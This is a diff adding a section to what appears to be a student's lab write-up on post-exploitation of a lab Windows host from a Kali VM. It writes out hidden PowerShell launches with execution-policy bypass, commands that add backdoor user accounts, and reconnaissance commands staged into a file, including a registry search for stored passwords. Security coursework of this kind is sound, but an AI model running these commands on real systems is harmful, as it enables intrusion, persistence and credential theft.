@@ -157,4 +157,62 @@ If you scroll through this list, you will see that Mimikatz has has extracted pa
 
 ## Deliverable #7 - Submit proof of successfully running Mimikatz.
 
-View last 3 screenshots.
+See last 3 screenshots.
+
+# Task #2 – Execution, Exfiltration, and Impact
+
+We will perform a simple exfiltration task to get data **out** of wks01 and back onto the kali VM
+
+exit the shell and run these commands from the **session** context:
+
+```execute -o Powershell.exe -nop -wind hidden -Exec Bypass "C:\Windows\SysWOW64\cmd.exe"```
+
+```execute -o net user /add user2 'Passw0rd!'```
+
+```execute -o net user /add user1 'Passw0rd!'```
+
+![image](https://github.com/user-attachments/assets/2c4b3623-d8de-4bcc-a564-12e8b7e82556)
+
+Now go back into **shell**
+
+and run each of the following commands. We will be filling ```C:\Users\Public\Documents\info.txt``` with all kinds of useful info about the computer.
+
+```Get-WinEvent -ListLog * >> C:\Users\Public\Documents\info.txt```
+
+```systeminfo | findstr /B /C:"OS Name" /C:"OS Version" >> C:\Users\Public\Documents\info.txt```
+
+```ipconfig /all >> C:\Users\Public\Documents\info.txt```
+
+```wmic service get name,displayname,pathname,startmode |findstr /i "auto" |findstr /i /v "c:\windows" >> C:\Users\Public\Documents\info.txt```
+
+```Schtasks /query /fo LIST /v >> C:\Users\Public\Documents\info.txt```
+
+```route PRINT >> C:\Users\Public\Documents\info.txt```
+
+```arp -a >> C:\Users\Public\Documents\info.txt```
+
+```netstat -ano >> C:\Users\Public\Documents\info.txt```
+
+```netsh firewall show state >> C:\Users\Public\Documents\info.txt```
+
+```reg query HKLM /f password /t REG_SZ /s >> C:\Users\Public\Documents\info.txt```
+
+```([System.Net.Dns]::GetHostByName(($env:computerName))).Hostname  >> C:\Users\Public\Documents\info.txt```
+
+```(Get-WmiObject Win32_ComputerSystem).Domain  >> C:\Users\Public\Documents\info.txt```
+
+```$Domain=(Get-WmiObject Win32_ComputerSystem).Domain```
+
+```Resolve-DNSName -type All -name $Domain  >> C:\Users\Public\Documents\info.txt```
+
+![image](https://github.com/user-attachments/assets/9b22984b-5abb-4cad-be09-694db725a50c)
+
+NOTE: the last command kept failing for some reason, and I couldn't figure out why. I ended up going into the VM and completing this specific command manually. Not ideal, but I wanted it in info.txt for completeness' sake.
+
+![image](https://github.com/user-attachments/assets/ddfc9755-d162-4b14-ab2c-8a6d041181fc)
+
+# Deliverable #8 - Submit proof of successfully running different execution commands on your victim’s system.
+
+See last two screenshots.
+
+
